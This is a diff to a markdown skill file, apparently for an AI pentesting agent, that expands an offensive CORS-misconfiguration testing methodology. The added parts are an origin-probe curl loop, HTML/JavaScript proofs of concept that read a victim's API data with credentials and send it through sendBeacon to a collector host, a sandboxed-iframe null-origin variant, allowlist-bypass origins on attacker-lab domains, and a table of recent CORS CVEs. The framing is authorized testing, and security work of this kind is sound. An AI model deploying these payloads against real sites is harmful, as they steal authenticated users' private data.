@@ -1,7 +1,7 @@
 ---
 name: godmode-cors
-description: "CORS misconfiguration testing for authorized web/API engagements: detect and exploit reflected/arbitrary origin reflection, null-origin trust (sandboxed iframe), trusted-subdomain and regex/prefix/suffix allowlist flaws, protocol/port-insensitive matching, and the interplay with Access-Control-Allow-Credentials. Covers credentialed cross-origin data theft, chaining a vulnerable or XSS'd subdomain, CORS-assisted CSRF, and the limits SameSite-Lax defaults impose. Load when a response carries Access-Control-Allow-Origin, when an API is read cross-origin with credentials, or when triaging a suspected CORS flaw."
-version: "1.0.0"
+description: "CORS misconfiguration testing for authorized web/API engagements: detect and exploit reflected/arbitrary origin reflection, null-origin trust (sandboxed iframe), trusted-subdomain and regex/prefix/suffix allowlist flaws, protocol/port-insensitive matching, wildcard+credentials reflection bugs, and the interplay with Access-Control-Allow-Credentials. Covers credentialed cross-origin data theft, chaining a vulnerable or XSS'd subdomain, CORS-assisted CSRF, Private Network Access / DNS-rebinding to internal services, and the limits SameSite-Lax defaults impose. Load when a response carries Access-Control-Allow-Origin, when an API is read cross-origin with credentials, or when triaging a suspected CORS flaw. Companion arsenal.md (origin-probe + PoC set) and bypasses.md (comparator-flaw tree)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API (cross-origin)"
@@ -68,6 +68,14 @@ sources:
   - title: "MDN — Cross-Origin Resource Sharing (CORS)"
     url: "https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS"
     kind: docs
+  - title: "NVD — CVE-2025-53092 (Strapi CORS origin reflection)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-53092"
+    date: "2025"
+    kind: cve
+  - title: "NVD — CVE-2025-62523 (PILOS origin reflection with ACAC:true)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-62523"
+    date: "2025"
+    kind: cve
 ---
 
 # CORS Misconfiguration — Offensive Testing Methodology
@@ -229,6 +237,45 @@ Then run the credentialed-fetch PoC from that origin.
 
 ---
 
+## Payload Arsenal
+
+Curated origin-probe set and credentialed-read PoCs. The **full set** — every origin permutation keyed to the comparator flaw it detects, `null`/`data:`/`blob:` vectors, subdomain-chain and regex-domain PoCs, preflight-forcing variants, and the DNS-rebinding internal-read scaffold — is in [`arsenal.md`](arsenal.md).
+
+```bash
+# Origin-reflection probe matrix (each row targets a different validator flaw):
+H='-H Cookie:session=<test>'; U=https://api.target.example/me
+for O in https://evil.test null https://target.example.evil.test https://evil-target.example \
+         https://sub.target.example http://target.example https://target.example:1337 \
+         https://nottarget.example https://target.example.evil.test; do
+  echo "== $O"; curl -sD - -o /dev/null $U -H "Origin: $O" $H | grep -i 'access-control-allow'
+done
+# Win condition: ACAO echoes YOUR controllable origin AND ACAC: true
+```
+
+```html
+<!-- 1. Arbitrary reflected origin + credentials: read victim data cross-origin -->
+<script>
+fetch('https://api.target.example/me',{credentials:'include'})
+  .then(r=>r.text()).then(d=>navigator.sendBeacon('https://collector.your-lab.test/x',d));
+</script>
+
+<!-- 2. null-origin trust via sandboxed iframe (sends Origin: null) -->
+<iframe sandbox="allow-scripts" srcdoc="
+  &lt;script&gt;fetch('https://api.target.example/me',{credentials:'include'})
+    .then(r=>r.text()).then(d=>parent.postMessage(d,'*'));&lt;/script&gt;"></iframe>
+<script>onmessage=e=>navigator.sendBeacon('https://collector.your-lab.test/x',e.data);</script>
+```
+
+```text
+# 3. Registrable-domain PoCs by comparator flaw (host the fetch PoC on the matching origin):
+contains("target.example")     -> https://target.example.attacker-lab.test
+startsWith("https://target")   -> https://target.attacker-lab.test
+unescaped-dot regex target.ex  -> https://targetxexample.attacker-lab.test
+any *.target.example trusted   -> chain subdomain XSS/takeover (see arsenal.md / godmode-xss)
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this table dated and sourced; refresh on every `last_verified` bump.
@@ -240,24 +287,35 @@ Keep this table dated and sourced; refresh on every `last_verified` bump.
 | ongoing | **Prefix/suffix/unanchored-regex allowlist flaws** — register/host a matching domain | Hand-rolled origin validation | Intigriti CORS guide (2025) |
 | ongoing | **Trusted-subdomain chaining** — subdomain XSS/takeover → read main API with creds | Any-subdomain allowlists | PortSwigger; Intigriti |
 | ongoing | **Impact context: SameSite=Lax defaults** reduce cookie-based CORS exploitability — but token/`Authorization`-header auth and non-cookie creds remain fully exposed | Modern browsers | Intigriti note; verify per target |
+| 2025 | **CVE-2025-53092** — Strapi (< 5.20.0) default CORS middleware reflects the `Origin` header without validation → sensitive data exposure; fix = explicit origin allowlist | Strapi CMS APIs | NVD/vendor advisory (verify version) |
+| 2025 | **CVE-2025-62523** — PILOS (< 4.8.0) reflects `Origin` while `ACAC: true` → credentialed cross-origin API read | PILOS | NVD (verify) |
+| 2025 | **CVE-2025-51605** — Shopizer 3.2.7 reflects client `Origin` into ACAO with credentials enabled | Shopizer e-commerce | NVD (verify) |
+| 2024 | **CVE-2024-8024** — Youdao QAnything 1.4.1 accepts arbitrary `Origin` + returns `ACAC: true` | QAnything | NVD (verify) |
+| 2025 | **CVE-2025-25234** — Omnissa UAG CORS bypass lets a network-adjacent actor bypass admin-configured CORS to reach sensitive networks | Omnissa Unified Access Gateway | vendor advisory (verify) |
+| recurring | **Framework wildcard+credentials reflection** — e.g. Starlette `CORSMiddleware` with `allow_origins=['*']` + `allow_credentials=True` reflects the request `Origin` (not literal `*`), producing an exploitable credentialed read | FastAPI/Starlette and similar middleware defaults | GitHub Advisory (verify exact ID/version) |
 
-Do not invent CVE numbers; cite the vendor advisory for any product-specific CORS CVE.
+Do not invent CVE numbers; cite the vendor advisory for any product-specific CORS CVE. The 2024–2025 pattern is identical across products: **echoing an arbitrary `Origin` while `Access-Control-Allow-Credentials: true`** — exactly the crown-jewel finding. Confirm the version and advisory before citing.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+Origin-validation bypasses, each tied to the comparator flaw it exploits. The **full comparator-flaw tree** — exact string logic (`startsWith`/`endsWith`/`contains`/unanchored-regex/split-on-dot), the test origin that defeats each, preflight pitfalls, and the Private-Network-Access / DNS-rebinding route to internal services — is in [`bypasses.md`](bypasses.md).
 
 ```text
 # Origin-validation bypasses to try when the obvious reflection is blocked:
-- subdomain under an allowed apex you can control/takeover
-- null via sandboxed iframe when explicit origins are rejected
+- subdomain under an allowed apex you can control/takeover  (any *.target trusted)
+- null via sandboxed iframe / data: / blob: when explicit origins are rejected
 - protocol downgrade (http://) if only the host is compared
 - added port (:1337) if the comparator strips ports
+- parent-domain suffix:   https://target.example.attacker-lab.test (endsWith/contains)
+- prefix:                 https://target.attacker-lab.test         (startsWith)
+- unescaped-dot regex:    https://targetxexample.attacker-lab.test
 - unicode/case tricks only if the comparator is case/representation-insensitive (rare; verify)
 - for allowlists keyed on a reflected header other than Origin (e.g. Referer), test that header too
 ```
 
-Always confirm the exact comparison logic empirically — CORS validators differ wildly between frameworks.
+Always confirm the exact comparison logic empirically — CORS validators differ wildly between frameworks — and test the **preflight (`OPTIONS`)** as well as the actual request, since the server must reflect your origin on both.
 
 ---
 
